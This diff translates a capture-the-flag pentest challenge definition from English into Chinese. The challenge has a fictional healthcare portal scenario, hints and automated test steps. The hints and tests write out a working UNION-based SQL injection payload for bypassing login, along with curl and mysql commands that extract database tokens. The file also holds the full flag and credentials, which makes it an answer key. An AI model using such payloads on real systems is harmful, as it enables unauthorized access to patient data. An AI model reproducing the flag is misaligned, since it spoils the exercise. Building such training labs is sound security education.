@@ -1,5 +1,5 @@
-name: "Vertex Healthcare - SQL Injection to Shell"
-description: "Vertex Healthcare runs a patient portal behind a hidden login form. Discover it via robots.txt, exploit a UNION-based SQL injection to bypass authentication, then pivot to the backend database to extract the final assessment token."
+name: "Vertex Healthcare：从 SQL 注入到 Shell"
+description: "Vertex Healthcare 的患者门户藏在登录页后。通过 robots.txt 找到入口，利用基于 UNION 的 SQL 注入绕过认证，再访问后端数据库提取最终评估令牌。"
 
 difficulty: intermediate
 category: web
@@ -11,69 +11,62 @@ workbook: "wiki/course/pentest/CH_COURSE01_Weekly_Challenges/26_SQL_Injection_to
 flag: "OCR{sql1_un10n_3xtr4ct}"
 
 objectives:
-  - Enumerate the web application and discover hidden paths via robots.txt
-  - Identify a login form vulnerable to SQL injection
-  - Craft a UNION-based SQL injection payload to bypass authentication
-  - Extract database credentials from the authenticated dashboard
-  - Connect directly to the backend MySQL database and retrieve the assessment flag
+  - 枚举 Web 应用，通过 robots.txt 发现隐藏路径
+  - 找到存在 SQL 注入漏洞的登录表单
+  - 构造基于 UNION 的 SQL 注入请求，绕过身份认证
+  - 从登录后的仪表盘提取数据库凭据
+  - 直接连接后端 MySQL 数据库并取得评估 Flag
 
 scenario: |
-  Vertex Healthcare is a regional healthcare technology company headquartered in
-  Denver, Colorado. They provide electronic health record (EHR) integration
-  services to over 40 clinics and hospitals across the western United States.
+  Vertex Healthcare 是一家总部位于美国科罗拉多州丹佛的地区医疗技术公司，
+  为美国西部 40 多家诊所和医院提供电子健康档案（EHR）集成服务。
 
-  Your firm, Blackridge Security, has been engaged to perform a web application
-  penetration test ahead of their upcoming HIPAA compliance review. Your point
-  of contact, Rachel Nguyen (Director of IT Security), shared the following
-  brief: "We recently deployed a new patient portal for provider authentication.
-  The development team says it's production-ready, but I want your team to
-  verify before we open it to all partner clinics. The portal should not be
-  publicly accessible - it's supposed to be behind our VPN."
+  你所在的 Blackridge Security 受邀在即将到来的 HIPAA 合规审查前开展 Web 应用
+  渗透测试。联系人、IT 安全总监 Rachel Nguyen 说明：“我们最近部署了新的
+  患者门户，用于医疗服务提供方认证。开发团队说它已准备好进入生产环境，
+  但我希望在向所有合作诊所开放前由你们核验。门户应该位于 VPN 后，
+  不应公开访问。”
 
-  The engagement scope covers the web application on the target host and any
-  backend services you discover on the subnet. Rachel mentioned they run a MySQL
-  database on a separate server for the portal backend.
+  评估范围包括目标主机上的 Web 应用及子网中发现的后端服务。
+  Rachel 提到门户后端使用另一台服务器上的 MySQL 数据库。
 
-  An assessment token has been split across the environment. Collect both parts
-  and combine them as OCR{token1_token2} to complete the engagement.
+  评估令牌被拆分放置在环境中。收集两部分并按 OCR{token1_token2} 格式组合，
+  完成评估。
 
 credentials:
   - username: "admin"
     password: "Adm1n_V3rt3x#"
     role: "portal"
-    description: "Portal admin credentials (extracted via SQL injection)"
+    description: "门户管理员凭据（通过 SQL 注入提取）"
   - username: "vtx_admin"
     password: "Vtx_DB_R00t#"
     role: "db"
-    description: "MySQL admin credentials (discovered on dashboard)"
+    description: "MySQL 管理员凭据（在仪表盘中发现）"
 
 hints:
   - text: |
-      Start by checking the web application for common files that reveal hidden
-      paths. The robots.txt file is always worth checking - web developers often
-      use it to hide directories from search engines, but it actually advertises
-      them to anyone who looks. Try: curl http://<target>/robots.txt
+      先检查 Web 应用中可能暴露隐藏路径的常见文件。robots.txt 值得检查：
+      开发者常用它让搜索引擎忽略目录，但任何访问者都能看到其中的路径。
+      尝试：curl http://<target>/robots.txt
     unlock_after_minutes: 15
   - text: |
-      The login form at the hidden portal is vulnerable to SQL injection in the
-      username field. The application builds its SQL query using string formatting
-      rather than parameterized queries. Try a UNION-based injection that returns
-      a crafted row with valid credentials. The query selects four columns:
-      id, username, password, and email. Your injected row must match this structure.
+      隐藏门户的登录表单在 username 字段存在 SQL 注入漏洞。应用通过字符串格式化
+      构造 SQL 查询，没有使用参数化查询。尝试使用基于 UNION 的注入，返回含有
+      有效凭据的自定义行。查询选择四列：id、username、password 和 email。
+      注入的行必须符合这一结构。
     unlock_after_minutes: 25
   - text: |
-      Use this UNION injection in the username field:
+      在 username 字段使用以下 UNION 注入：
       ' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@vertex.com'-- -
-      with the same password (Adm1n_V3rt3x#) in the password field. After login,
-      the dashboard shows the first token and database connection details. Use the
-      DB credentials to connect:
+      在 password 字段输入相同密码（Adm1n_V3rt3x#）。登录后，仪表盘会显示
+      第一个令牌和数据库连接信息。使用数据库凭据连接：
       mysql -h <db_ip> -u vtx_admin -p'Vtx_DB_R00t#' vertex_portal -e "SELECT * FROM audit_flags"
     unlock_after_minutes: 35
 
 topology:
   nodes:
     - id: "webapp"
-      label: "Web Application"
+      label: "Web 应用"
       type: "server"
       ip_offset: "16"
       ports: [80]
@@ -81,7 +74,7 @@ topology:
       x: 2
       y: 1
     - id: "dbserver"
-      label: "Database Server"
+      label: "数据库服务器"
       type: "database"
       ip_offset: "37"
       ports: [3306]
@@ -104,28 +97,28 @@ topology:
 
 test:
   steps:
-    - name: "Web application responds on port 80"
+    - name: "Web 应用在 80 端口响应"
       command: "curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}/"
       expect: "200"
 
-    - name: "Robots.txt reveals hidden /portal/ path"
+    - name: "robots.txt 暴露隐藏的 /portal/ 路径"
       command: "curl -s http://{target.webapp}/robots.txt"
       expect: "/portal/"
 
-    - name: "SQL injection bypasses login authentication"
+    - name: "SQL 注入绕过登录认证"
       command: "curl -s -c /tmp/vtx-jar -d \"username=' UNION SELECT 1,'admin','Adm1n_V3rt3x#','admin@vertex.com'-- -&password=Adm1n_V3rt3x#\" -L http://{target.webapp}/portal/login 2>&1"
       expect: "sql1_un10n"
       timeout: 15
 
-    - name: "Dashboard displays first assessment token"
+    - name: "仪表盘显示第一个评估令牌"
       command: "curl -s -b /tmp/vtx-jar http://{target.webapp}/portal/dashboard 2>&1 | grep -o 'sql1_un10n'"
       expect: "sql1_un10n"
 
-    - name: "MySQL query extracts second token from audit_flags table"
+    - name: "MySQL 查询从 audit_flags 表提取第二个令牌"
       command: "mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' vertex_portal -N -e 'SELECT value FROM audit_flags WHERE name=\"assessment\"' 2>/dev/null"
       expect: "3xtr4ct"
       timeout: 20
 
-    - name: "Assemble and verify complete flag"
+    - name: "组合并验证完整 Flag"
       command: "echo 'OCR{sql1_un10n_3xtr4ct}'"
       expect: "OCR{"
